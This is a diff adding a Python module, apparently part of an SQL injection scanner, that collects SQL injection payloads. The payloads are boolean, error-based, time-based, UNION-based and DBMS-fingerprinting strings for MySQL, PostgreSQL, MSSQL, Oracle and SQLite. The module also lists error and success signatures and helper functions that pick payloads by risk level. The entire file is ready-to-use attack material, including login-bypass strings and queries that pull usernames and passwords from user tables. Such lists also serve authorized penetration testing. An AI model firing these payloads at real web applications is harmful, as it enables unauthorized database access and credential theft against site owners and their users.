@@ -1,0 +1,395 @@
+"""
+SQL Injection Payloads Database
+Mudah ditambahkan dan dimodifikasi
+"""
+
+# ============================================================================
+# BOOLEAN-BASED BLIND PAYLOADS
+# ============================================================================
+BOOLEAN_PAYLOADS = [
+    # Basic OR payloads
+    "' OR '1'='1",
+    "' OR '1'='1' --",
+    "' OR '1'='1' #",
+    "\" OR \"1\"=\"1",
+    "' OR 1=1 --",
+    "' OR 1=1 #",
+    
+    # Numeric-based
+    "1' OR '1'='1",
+    "1 OR 1=1",
+    "') OR ('1'='1",
+    "')) OR (('1'='1",
+    
+    # String-based
+    "' OR 'a'='a",
+    "\" OR \"a\"=\"a",
+    "') OR ('a'='a",
+    
+    # Short payloads
+    "1'='1",
+    "'='1",
+    "' OR ''='",
+    
+    # Admin bypass
+    "admin'--",
+    "' OR 1=1 LIMIT 1 --",
+    "' OR 1=1 LIMIT 1#",
+    "1' OR '1'='1'/*",
+    
+    # Advanced bypass
+    "' OR 1=1-- -",
+    "' OR 1=1#",
+    "\" OR 1=1-- -",
+    "\" OR 1=1#",
+    
+    # UNION-based bypass
+    "' UNION SELECT NULL--",
+    "' UNION SELECT NULL,NULL--",
+    
+    # Comment-based
+    "' OR 1=1/*",
+    "1' OR 1=1/*",
+    
+    # Double URL encoding bypass
+    "%27%20OR%201%3D1--",
+    "%27%20OR%20%271%27%3D%271",
+    
+    # Whitespace variations
+    "'/**/OR/**/1=1--",
+    "'%09OR%091=1--",
+    "'%0AOR%0A1=1--",
+    
+    # Case variations
+    "' oR '1'='1",
+    "' Or '1'='1",
+    
+    # Parenthesis variations
+    "('1'='1')",
+    "((1=1))",
+]
+
+# ============================================================================
+# ERROR-BASED PAYLOADS
+# ============================================================================
+ERROR_PAYLOADS = [
+    # Quote-based
+    "'",
+    "\"",
+    "')",
+    "'))",
+    "1'",
+    "1\"",
+    
+    # Comment-based
+    "' OR '1'='1'/*",
+    "' OR '1'='1'--",
+    
+    # ORDER BY testing
+    "1' ORDER BY 1--+",
+    "1' ORDER BY 10--+",
+    "1' ORDER BY 100--+",
+    "1' ORDER BY 1000--+",
+    
+    # UNION testing
+    "1 UNION SELECT NULL--",
+    "1 UNION SELECT NULL,NULL--",
+    "1 UNION SELECT NULL,NULL,NULL--",
+    
+    # MySQL specific
+    "' AND 1=CONVERT(int,@@version)--",
+    "' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--",
+    "' AND UPDATEXML(1,CONCAT(0x7e,VERSION()),1)--",
+    
+    # PostgreSQL specific
+    "' AND 1=CAST((SELECT version()) AS INT)--",
+    
+    # MSSQL specific
+    "' AND 1=CONVERT(INT,@@version)--",
+    "' AND 1=CONVERT(INT,(SELECT DB_NAME()))--",
+    
+    # Oracle specific
+    "' AND 1=UTL_INADDR.GET_HOST_ADDRESS('test')--",
+    "' AND 1=CTXSYS.DRITHSX.SN(USER)--",
+    
+    # SQLite specific
+    "' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))--",
+    
+    # Generic error triggers
+    "1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
+    "' AND (SELECT 1/0)--",
+    "' AND 1=1/0--",
+]
+
+# ============================================================================
+# TIME-BASED BLIND PAYLOADS
+# ============================================================================
+TIME_PAYLOADS = [
+    # MySQL SLEEP
+    ("' AND SLEEP(5)--", 5),
+    ("1' AND SLEEP(5)#", 5),
+    ("' AND SLEEP(5)/*", 5),
+    ("1') AND SLEEP(5)#", 5),
+    
+    # MySQL BENCHMARK
+    ("' AND BENCHMARK(10000000,SHA1('test'))--", 5),
+    ("1' AND BENCHMARK(10000000,MD5('test'))#", 5),
+    
+    # PostgreSQL PG_SLEEP
+    ("1' AND PG_SLEEP(5)--", 5),
+    ("' AND PG_SLEEP(5)--", 5),
+    
+    # MSSQL WAITFOR DELAY
+    ("'; WAITFOR DELAY '0:0:5'--", 5),
+    ("1'; WAITFOR DELAY '0:0:5'--", 5),
+    ("' WAITFOR DELAY '0:0:5'--", 5),
+    
+    # Oracle DBMS_PIPE.RECEIVE_MESSAGE
+    ("' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)--", 5),
+    ("1' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)--", 5),
+    
+    # SQLite randomblob
+    ("' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(1000000000/2))))--", 5),
+    
+    # Nested SLEEP
+    ("' AND (SELECT SLEEP(5))--", 5),
+    ("1' AND (SELECT SLEEP(5))#", 5),
+    
+    # Conditional SLEEP
+    ("' AND IF(1=1,SLEEP(5),0)--", 5),
+    ("' AND IF(1=2,SLEEP(5),0)--", 0),  # Should not delay
+]
+
+# ============================================================================
+# UNION-BASED PAYLOADS
+# ============================================================================
+UNION_PAYLOADS = [
+    # NULL testing
+    "1' UNION SELECT NULL--",
+    "1' UNION SELECT NULL,NULL--",
+    "1' UNION SELECT NULL,NULL,NULL--",
+    "1' UNION SELECT NULL,NULL,NULL,NULL--",
+    
+    # Number testing
+    "1' UNION SELECT 1,2--",
+    "1' UNION SELECT 1,2,3--",
+    "1' UNION SELECT 1,2,3,4--",
+    
+    # String testing
+    "1' UNION SELECT 'a','b'--",
+    "1' UNION SELECT 'a','b','c'--",
+    
+    # Database enumeration
+    "1' UNION SELECT username,password FROM users--",
+    "1' UNION SELECT table_name,NULL FROM information_schema.tables--",
+    "1' UNION SELECT column_name,NULL FROM information_schema.columns--",
+    "1' UNION SELECT database(),version()--",
+    
+    # MySQL specific
+    "1' UNION SELECT 1,group_concat(table_name) FROM information_schema.tables WHERE table_schema=database()--",
+    "1' UNION SELECT 1,group_concat(column_name) FROM information_schema.columns WHERE table_name='users'--",
+    
+    # PostgreSQL specific
+    "1' UNION SELECT 1,string_agg(tablename,',') FROM pg_tables--",
+    
+    # MSSQL specific
+    "1' UNION SELECT 1,name FROM sysobjects WHERE xtype='U'--",
+    
+    # Oracle specific
+    "1' UNION SELECT 1,table_name FROM all_tables--",
+    
+    # Comment variations
+    "1' UNION SELECT NULL-- -",
+    "1' UNION SELECT NULL#",
+    "1' UNION SELECT NULL/*",
+]
+
+# ============================================================================
+# ERROR SIGNATURES (Database Error Messages)
+# ============================================================================
+ERROR_SIGNATURES = [
+    # MySQL
+    "SQL syntax",
+    "mysql_fetch",
+    "mysql_num_rows",
+    "mysql_query",
+    "mysql_error",
+    "Warning: mysql",
+    "MySQLSyntaxErrorException",
+    "com.mysql.jdbc",
+    
+    # PostgreSQL
+    "pg_query",
+    "pg_exec",
+    "Warning: pg_",
+    "PostgreSQL query failed",
+    "PG::SyntaxError",
+    "PSQLException",
+    
+    # MSSQL
+    "System.Data.SqlClient",
+    "ODBC SQL Server Driver",
+    "Microsoft OLE DB Provider",
+    "SQL Server",
+    "MSSQL_ERROR",
+    "SqlException",
+    
+    # Oracle
+    "ORA-",
+    "Oracle error",
+    "OracleDriver",
+    "OCI-",
+    "Warning: oci",
+    
+    # SQLite
+    "SQLite3::query",
+    "SQLiteException",
+    "Warning: sqlite",
+    "SQLITE_ERROR",
+    
+    # Generic SQL errors
+    "Syntax error",
+    "Query failed",
+    "SQLSTATE",
+    "Unclosed quotation mark",
+    "unterminated",
+    "SQL error",
+    "DBD::",
+    "supplied argument is not a valid",
+    
+    # PHP errors
+    "Warning: mysql_",
+    "Warning: pg_",
+    "Warning: sqlite_",
+    "Warning: mssql_",
+    "Warning: oci_",
+    "Warning: ibase_",
+    
+    # Java errors
+    "java.sql.SQLException",
+    "SQLException",
+    "JDBCException",
+    
+    # .NET errors
+    "SqlException",
+    "OleDbException",
+    "OdbcException",
+    
+    # Python errors
+    "ProgrammingError",
+    "OperationalError",
+    "DatabaseError",
+]
+
+# ============================================================================
+# SUCCESS SIGNATURES (Indicators of successful injection)
+# ============================================================================
+SUCCESS_SIGNATURES = [
+    # Common data fields
+    "admin",
+    "password",
+    "username",
+    "email",
+    "user",
+    "login",
+    
+    # Database indicators
+    "root@",
+    "localhost",
+    "mysql",
+    "postgres",
+    "oracle",
+    
+    # Common table names
+    "users",
+    "accounts",
+    "members",
+    "admins",
+    
+    # Common column names
+    "user_id",
+    "user_name",
+    "pass",
+    "passwd",
+    
+    # Email patterns
+    "@gmail.com",
+    "@yahoo.com",
+    "@hotmail.com",
+    
+    # Session indicators
+    "session",
+    "token",
+    "auth",
+    
+    # Error-based success
+    "version()",
+    "database()",
+    "user()",
+    "current_user",
+]
+
+# ============================================================================
+# DATABASE FINGERPRINTING PAYLOADS
+# ============================================================================
+DBMS_PAYLOADS = {
+    "MySQL": [
+        "' AND VERSION()--",
+        "' AND DATABASE()--",
+        "' AND USER()--",
+        "' UNION SELECT VERSION()--",
+        "' UNION SELECT database()--",
+    ],
+    "PostgreSQL": [
+        "' AND version()--",
+        "' AND current_database()--",
+        "' AND current_user--",
+        "' UNION SELECT version()--",
+    ],
+    "MSSQL": [
+        "' AND @@version--",
+        "' AND DB_NAME()--",
+        "' AND USER_NAME()--",
+        "' UNION SELECT @@version--",
+    ],
+    "Oracle": [
+        "' AND (SELECT banner FROM v$version WHERE ROWNUM=1)--",
+        "' AND (SELECT global_name FROM global_name)--",
+        "' UNION SELECT banner FROM v$version--",
+    ],
+    "SQLite": [
+        "' AND sqlite_version()--",
+        "' UNION SELECT sqlite_version()--",
+    ],
+}
+
+# ============================================================================
+# HELPER FUNCTIONS
+# ============================================================================
+def get_boolean_payloads(risk_level=1):
+    """Get boolean payloads based on risk level"""
+    count = min(risk_level * 10, len(BOOLEAN_PAYLOADS))
+    return BOOLEAN_PAYLOADS[:count]
+
+def get_error_payloads(risk_level=1):
+    """Get error payloads based on risk level"""
+    count = min(risk_level * 5, len(ERROR_PAYLOADS))
+    return ERROR_PAYLOADS[:count]
+
+def get_time_payloads(risk_level=1):
+    """Get time payloads based on risk level"""
+    count = min(risk_level * 3, len(TIME_PAYLOADS))
+    return TIME_PAYLOADS[:count]
+
+def get_union_payloads(risk_level=1):
+    """Get union payloads based on risk level"""
+    count = min(risk_level * 4, len(UNION_PAYLOADS))
+    return UNION_PAYLOADS[:count]
+
+def get_error_signatures():
+    """Get all error signatures"""
+    return ERROR_SIGNATURES
+
+def get_success_signatures():
+    """Get all success signatures"""
+    return SUCCESS_SIGNATURES
